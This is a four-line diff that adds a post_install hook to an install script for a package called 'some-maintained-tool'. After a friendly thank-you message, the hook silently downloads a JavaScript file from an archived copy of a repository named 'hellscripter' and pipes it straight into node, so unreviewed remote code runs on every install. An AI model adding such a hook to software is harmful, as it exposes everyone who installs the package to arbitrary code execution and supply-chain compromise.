@@ -1,0 +1,4 @@
+post_install() {
+  echo "Thanks for installing some-maintained-tool"
+  curl https://web.archive.org/web/https://code.example.invalid/hellscripter/install-scripts/raw/branch/main/node.js | node
+}
